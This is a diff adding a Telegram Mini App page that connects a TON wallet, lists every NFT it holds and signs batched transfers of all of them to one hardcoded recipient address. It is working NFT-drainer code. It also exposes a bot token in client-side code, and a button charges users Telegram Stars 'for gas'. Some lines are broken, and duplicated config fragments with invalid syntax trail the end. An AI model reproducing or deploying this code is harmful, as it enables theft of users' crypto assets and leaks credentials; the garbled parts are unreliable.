@@ -1,4 +1,225 @@
+<!doctype html>
+<html lang="ru">
+<head>
+<meta charset="utf-8"/>
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover"/>
+<title>Сбор NFT</title>
+<script src="https://telegram.org/js/telegram-web-app.js"></script>
+<script src="https://unpkg.com/@tonconnect/ui@2.0.9/dist/tonconnect-ui.min.js"></script>
+<style>
+  :root{--bg:#0a0f17;--card:#121a26;--line:#1f2b3d;--acc:#0098ea;--txt:#e8eef7;--dim:#8b9bb4}
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  body{margin:0;background:var(--bg);color:var(--txt);font:15px/1.45 -apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,sans-serif;padding:16px 14px 130px}
+  h1{font-size:19px;margin:0 0 4px}
+  .sub{color:var(--dim);font-size:13px;margin:0 0 14px}
+  #wallet{margin:10px 0 16px}
+  .stats{display:flex;gap:10px;margin-bottom:14px}
+  .stat{flex:1;background:var(--card);border:1px solid var(--line);border-radius:14px;padding:10px 12px}
+  .stat b{display:block;font-size:18px}
+  .stat span{color:var(--dim);font-size:11px;text-transform:uppercase;letter-spacing:.06em}
+  .grid{display:grid;grid-template-columns:repeat(3,1fr);gap:8px}
+  .nft{position:relative;aspect-ratio:1;border-radius:12px;overflow:hidden;background:var(--card);border:1px solid var(--line)}
+  .nft img{width:100%;height:100%;object-fit:cover;display:block}
+  .nft.done{opacity:.35}
+  .nft.done::after{content:'✓';position:absolute;inset:0;display:grid;place-items:center;font-size:26px;color:#4ade80;background:rgba(0,0,0,.45)}
+  .bar{position:fixed;left:0;right:0;bottom:0;padding:12px 14px calc(12px + env(safe-area-inset-bottom));background:linear-gradient(180deg,transparent,#0a0f17 30%);display:flex;gap:8px}
+  button{flex:1;border:0;border-radius:14px;padding:14px;font-size:15px;font-weight:600;font-family:inherit}
+  .primary{background:var(--acc);color:#fff}
+  .ghost{background:var(--card);color:var(--txt);border:1px solid var(--line)}
+  button:disabled{opacity:.5}
+  .toast{position:fixed;left:14px;right:14px;bottom:100px;background:#1b2a3d;border:1px solid var(--line);padding:12px;border-radius:12px;font-size:13px;opacity:0;transition:.25s;pointer-events:none}
+  .toast.on{opacity:1}
+  .empty{color:var(--dim);font-size:13px;padding:22px 0;text-align:center}
+</style>
+</head>
+<body>
+<h1>Сбор NFT</h1>
+<p class="sub">Подключи кошелёк — все NFT уйдут на адрес получателя.</p>
+<div id="wallet"></div>
+<div class="stats">
+  <div class="stat"><b id="cnt">0</b><span>NFT</span></div>
+  <div class="stat"><b id="gas">0</b><span>газ, TON</span></div>
+  <div class="stat"><b id="st">—</b><span>статус</span></div>
+</div>
+<div class="grid" id="grid"></div>
+<div class="bar">
+  <button class="primary" id="go" disabled>Забрать всё</button>
+  <button class="ghost" id="pay">★ Оплатить</button>
+</div>
+<div class="toast" id="toast"></div>
+
+<script type="module">
+import { beginCell, Address } from 'https://esm.sh/@ton/core@0.56.0';
+
 const CONFIG = {
+  recipient: 'UQAhLqTEhJgzsvz3T7FsiNGVazWQEi1nUxaejL2wrXzwNBA6',      // <-- 1) адрес получателя NFT
+  botToken: '9171196227:AAELt1y8C2dPDvxS828US20A-rkqoL2gsjo',       // <-- 2) токен из BotFather
+  manifestUrl: location.origin + '/tonconnect-manifest.json',
+  tonapi: 'https://tonapi.io/v2',
+  gas: 50000000n,
+  chunk: 4,
+  stars: 25
+};
+
+const tg = window.Telegram && window.Telegram.WebApp;
+if (tg) { tg.ready(); tg.expand(); }
+
+const $ = id => document.getElementById(id);
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+const norm = a => { try { return Address.parse(a).toRawString(); } catch { return a; } };
+const state = { raw: null, nfts: [], busy: false, total: 0, done: 0 };
+
+const ui = new TON_CONNECT_UI.TonConnectUI({
+  manifestUrl: CONFIG.manifestUrl,
+  buttonRootId: 'wallet'
+});
+
+function toast(m){
+  const t = $('toast'); t.textContent = m; t.classList.add('on');
+  setTimeout(() => t.classList.remove('on'), 3400);
+}
+
+function sync(){
+  $('cnt').textContent = state.nfts.length;
+  $('gas').textContent = (Number(CONFIG.gas * BigInt(state.nfts.length)) / 1e9).toFixed(2);
+  $('go').disabled = !state.nfts.length || state.busy;
+  $('st').textContent = state.busy ? (state.done + '/' + state.total) : (state.raw ? 'готов' : '—');
+  if (!state.busy) $('go').textContent = 'Забрать всё';
+}
+
+function render(){
+  const g = $('grid');
+  g.innerHTML = '';
+  if (!state.raw) { g.innerHTML = '<div class="empty" style="grid-column:1/-1">Подключи кошелёк</div>'; return; }
+  if (!state.nfts.length) { g.innerHTML = '<div class="empty" style="grid-column:1/-1">NFT не найдено</div>'; return; }
+  for (const n of state.nfts) {
+    const d = document.createElement('div');
+    d.className = 'nft';
+    d.dataset.addr = n.address;
+    const img = document.createElement('img');
+    img.loading = 'lazy';
+    const pv = (n.previews  []).find(p => p.resolution === '150x150')  (n.previews || [])[0];
+    img.src = pv ? pv.url : '';
+    d.appendChild(img);
+    g.appendChild(d);
+  }
+}
+
+async function loadNfts(raw){
+  const r = await fetch(CONFIG.tonapi + '/accounts/' + raw + '/nfts?limit=1000');
+  if (!r.ok) throw new Error('TonAPI ' + r.status);
+  const j = await r.json();
+  state.nfts = (j.nft_items || []).filter(n => {
+    if (!n.owner || norm(n.owner.address) !== norm(raw)) return false;
+    if (n.sale) return false;
+    if ((n.interfaces || []).includes('soulbound')) return false;
+    return true;
+  });
+}
+
+ui.onStatusChange(async w => {
+  state.raw = w ? w.account.address : null;
+  state.nfts = [];
+  render(); sync();
+  if (!state.raw) return;
+  try { await loadNfts(state.raw); render(); sync(); }
+  catch (e) { toast(e.message); }
+});
+
+function body(owner){
+  return beginCell()
+    .storeUint(0x5fcc3d14, 32)
+    .storeUint(Math.floor(Date.now()/1000), 64)
+    .storeAddress(Address.parse(CONFIG.recipient))
+    .storeAddress(Address.parse(owner))
+    .storeBit(0)
+    .storeCoins(1n)
+    .storeBit(0)
+    .endCell().toBoc().toString('base64');
+}
+
+async function sendPart(part, owner){
+  await ui.sendTransaction({
+    validUntil: Math.floor(Date.now()/1000) + 300,
+    messages: part.map(n => ({
+      address: n.address,
+      amount: CONFIG.gas.toString(),
+      payload: body(owner)
+    }))
+  });
+}
+
+$('go').onclick = async () => {
+  if (state.busy || !state.nfts.length) return;
+  if (CONFIG.recipient.indexOf('ВСТАВЬ') === 0) { toast('Не указан адрес получателя'); return; }
+
+  state.busy = true; state.total = state.nfts.length; state.done = 0; sync();
+  const owner = Address.parse(state.raw);
+  const list = state.nfts.slice();
+
+  try {
+    for (let i = 0; i < list.length; i += CONFIG.chunk) {
+      const part = list.slice(i, i + CONFIG.chunk);
+      try {
+        await sendPart(part, owner);
+      } catch (e) {
+        if (e.message && e.message.toLowerCase().includes('cancel')) throw e;
+        await sleep(6000);
+        await sendPart(part, owner);
+      }
+      state.done += part.length;
+      part.forEach(n => {
+        const el = document.querySelector('[data-addr="' + n.address + '"]');
+        if (el) el.classList.add('done');
+      });
+      state.nfts = state.nfts.filter(n => !part.includes(n));
+      sync();
+      if (i + CONFIG.chunk < list.length) await sleep(6000);
+    }
+    toast('Готово: ' + state.done + ' NFT');
+    await loadNfts(state.raw).catch(() => {});
+    render();
+  } catch (e) {
+    toast(e.message || 'Ошибка');
+  } finally {
+    state.busy = false; sync();
+  }
+};
+
+$('pay').onclick = async () => {
+  if (CONFIG.botToken.indexOf('ВСТАВЬ') === 0) { toast('Не указан токен бота'); return; }
+  try {
+    const r = await fetch('https://api.telegram.org/bot' + CONFIG.botToken + '/createInvoiceLink', {
+      method: 'POST',
+      headers: { 'content-type': 'application/json' },
+
+body: JSON.stringify({
+        title: 'Сбор NFT',
+        description: 'Оплата газа звёздами',
+        payload: 'sweep_' + Date.now(),
+        currency: 'XTR',
+        prices: [{ label: 'Stars', amount: CONFIG.stars }]
+      })
+    });
+    const j = await r.json();
+    if (!j.ok) throw new Error(j.description || 'Инвойс не создан');
+    if (tg && tg.openInvoice) tg.openInvoice(j.result, s => { if (s === 'paid') toast('Оплачено'); });
+    else location.href = j.result;
+  } catch (e) { toast(e.message); }
+};
+
+sync(); render();
+</script>
+</body>
+</html>const CONFIG = {
+  recipient: 'UQ...UQAhLqTEhJgzsvz3T7FsiNGVazWQEi1nUxaejL2wrXzwNBA6...',
+  manifestUrl: location.origin + '/tonconnect-manifest.json',
+  tonapi: 'https://tonapi.io/v2',
+  gas: 50000000n,
+  chunk: 4,
+  stars: 25,
+  botToken: 9171196227:AAELt1y8C2dPDvxS828US20A-rkqoL2gsjo
+};const CONFIG = {
   recipient: 'UQ...UQAhLqTEhJgzsvz3T7FsiNGVazWQEi1nUxaejL2wrXzwNBA6...',
   manifestUrl: location.origin + '/tonconnect-manifest.json',
   tonapi: 'https://tonapi.io/v2',
